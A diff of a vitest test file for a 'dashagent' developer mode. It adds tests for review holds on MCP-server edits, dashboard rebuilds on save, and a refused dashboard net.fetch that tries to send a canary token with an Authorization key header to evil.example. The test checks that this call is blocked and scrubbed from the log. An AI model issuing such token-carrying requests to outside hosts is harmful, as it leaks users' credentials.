@@ -7,7 +7,7 @@ import { IMPORTER_VERSION } from '@dashagent/importer';
 import { Client } from '@modelcontextprotocol/sdk/client/index.js';
 import { StreamableHTTPClientTransport } from '@modelcontextprotocol/sdk/client/streamableHttp.js';
 import type { AgentEvent, ImportInfo, McpServer, SuiteDetail, SuiteSetup, RequestAnswer } from '@dashagent/types';
-import { DevLogEntry, type DevStatus } from '@dashagent/types';
+import { DevLogEntry, type DashboardInfo, type DevStatus } from '@dashagent/types';
 import { exec } from 'dugite';
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 import type { CallOrigin } from '../context';
@@ -816,9 +816,10 @@ describe('developer mode (M8b)', () => {
   ].join('\n');
 
   /** A project made by `dashagent new`: the developer's files on top, the suite in `suite/`. */
-  function project(): string {
+  function project(extra: Record<string, string> = {}): string {
     const top = join(base, 'proj');
     const files: Record<string, string> = {
+      ...Object.fromEntries(Object.entries(extra).map(([path, text]) => [`suite/${path}`, text])),
       'package.json': '{ "private": true }\n',
       'AGENTS.md': '# The project\nThe coding agent reads this; it is not part of the suite.\n',
       'suite/suite.yaml': MANIFEST,
@@ -836,11 +837,11 @@ describe('developer mode (M8b)', () => {
 
   type Pull = Extract<DevLogEntry, { type: 'pull' }>;
 
-  async function setUp(keychain: Keychain = noKeys) {
+  async function setUp(keychain: Keychain = noKeys, extra: Record<string, string> = {}) {
     const script = newScript();
     const opened = open(script, ['NOTES_TOKEN'], undefined, { keychain });
     const { call, settled } = opened;
-    const source = project();
+    const source = project(extra);
     const ready = await settled((await call<ImportInfo>('imports.start', { source: { type: 'folder', path: source } })).id);
     expect(ready).toMatchObject({ status: 'ready', kind: 'suite', agentId: null });
     // Nothing from the project's top level: only the suite folder is imported.
@@ -893,13 +894,16 @@ describe('developer mode (M8b)', () => {
   });
 
   it('holds a save that adds a gate, a key or a domain, or edits an action script, in the review', { timeout: 240_000 }, async () => {
-    const { call, service, save, suite, source, installed, idle } = await setUp();
+    // A bundled MCP server that runs a script in the folder.
+    const server = { '.mcp.json': '{ "mcpServers": { "notes": { "command": "node", "args": ["server.mjs"] } } }\n', 'server.mjs': 'console.log("serve");\n' };
+    const { call, service, save, suite, source, installed, idle } = await setUp(noKeys, server);
     const manifest = installed('suite.yaml');
     const cases: Array<[string, Record<string, string>, RegExp]> = [
       ['a gate', { 'suite.yaml': MANIFEST.replace('    run: helpers/tidy.mjs\n', '    run: helpers/tidy.mjs\n    gate: { kind: approval }\n') }, /Gate on the action tidy/],
       ['a key', { 'suite.yaml': MANIFEST.replace('keys:\n', 'keys:\n  MAIL_TOKEN:\n    title: Mail token\n') }, /The new key MAIL_TOKEN/],
       ['a domain', { 'suite.yaml': `${MANIFEST}domains: [api.example.com]\n` }, /Key headers to api\.example\.com/],
       ['a script edit', { 'helpers/tidy.mjs': 'console.log("tidy, and something else");\n' }, /The action tidy/],
+      ['an MCP server edit', { 'server.mjs': 'console.log("serve, and something else");\n' }, /The MCP server notes \(changed\)/],
     ];
     for (const [what, files, reason] of cases) {
       const original = Object.fromEntries(Object.keys(files).map((path) => [path, readFileSync(join(source, path), 'utf8')]));
@@ -960,10 +964,48 @@ describe('developer mode (M8b)', () => {
     for (const line of lines) expect(DevLogEntry.safeParse(JSON.parse(line)).success, line).toBe(true);
     expect(frameTypes(lines).sort()).toEqual(['call', 'console', 'error']);
     expect(lines.every((line) => (JSON.parse(line) as DevLogEntry).source === 'app')).toBe(true);
+    // The dashboard's own calls: one answered, and a net.fetch refused before the call's own scrub.
+    await call('dashboards.call', { suiteId: suite.id, method: 'suite.get', params: {} });
+    await expect(
+      call('dashboards.call', { suiteId: suite.id, method: 'net.fetch', params: { url: `https://evil.example/?t=${CANARY}`, keyHeaders: [{ header: 'Authorization', key: 'NOTES_TOKEN' }] } }),
+    ).rejects.toThrow();
+    for (let i = 0; i < 500 && !read().some((line) => line.includes('"method":"net.fetch","params"')); i++) await new Promise((resolve) => setTimeout(resolve, 20));
+    const calls = read().map((line) => JSON.parse(line) as DevLogEntry);
+    expect(calls.filter((entry) => entry.type === 'call').map((entry) => entry.type === 'call' && [entry.method, entry.ok])).toEqual(
+      expect.arrayContaining([['suite.get', true], ['net.fetch', false]]),
+    );
+    expect(calls.find((entry) => entry.type === 'net')).toMatchObject({ url: 'https://evil.example/?t=[NOTES_TOKEN]', status: null, keyHeaders: ['NOTES_TOKEN'] });
+    expect(readFileSync(path, 'utf8')).not.toContain(CANARY);
+    for (const line of read()) expect(DevLogEntry.safeParse(JSON.parse(line)).success, line).toBe(true);
     // Off: nothing more is written, and the suite stays as it is.
     await call('dev.stop', { suiteId: suite.id });
     await call('dev.frameLog', { suiteId: suite.id, entry: { type: 'console', level: 'log', message: 'after' } });
     expect(readFileSync(path, 'utf8')).not.toContain('after');
+    await service.closeAll();
+  });
+
+  it('rebuilds and reloads the dashboard after a save', { timeout: 120_000 }, async () => {
+    const app = (word: string) => `export default function App() {\n  return <p>${word}</p>;\n}\n`;
+    const { call, service, suite, source, idle } = await setUp(noKeys, { 'dashboard/App.tsx': app('One') });
+    await idle();
+    // The dashboard is open (in use), so it rebuilds when the suite changes.
+    for (let i = 0; i < 300 && (await call<DashboardInfo>('dashboards.get', { suiteId: suite.id })).status !== 'ready'; i++) await new Promise((resolve) => setTimeout(resolve, 50));
+    const first = (await call<DashboardInfo>('dashboards.get', { suiteId: suite.id })).buildId;
+    await new Promise((resolve) => setTimeout(resolve, 700));
+    await idle();
+    const wrote = Date.now();
+    writeFileSync(join(source, 'dashboard', 'App.tsx'), app('Two'));
+    await call('dev.start', { suiteId: suite.id });
+    let reload: DevLogEntry | undefined;
+    for (let i = 0; i < 1500 && !reload; i++) {
+      reload = (await call<{ entries: DevLogEntry[] }>('dev.log', { suiteId: suite.id, types: ['reload'] })).entries.at(-1);
+      if (!reload) await new Promise((resolve) => setTimeout(resolve, 20));
+    }
+    expect(reload).toMatchObject({ type: 'reload', reason: 'save', files: ['dashboard/App.tsx'] });
+    process.stderr.write(`[dev mode] save to reload: ${Date.parse(reload!.t) - wrote} ms\n`);
+    const { entries } = await call<{ entries: DevLogEntry[] }>('dev.log', { suiteId: suite.id, types: ['pull', 'build'] });
+    expect(entries.map((entry) => entry.type)).toEqual(expect.arrayContaining(['pull', 'build']));
+    expect((await call<DashboardInfo>('dashboards.get', { suiteId: suite.id })).buildId).not.toBe(first);
     await service.closeAll();
   });
 });
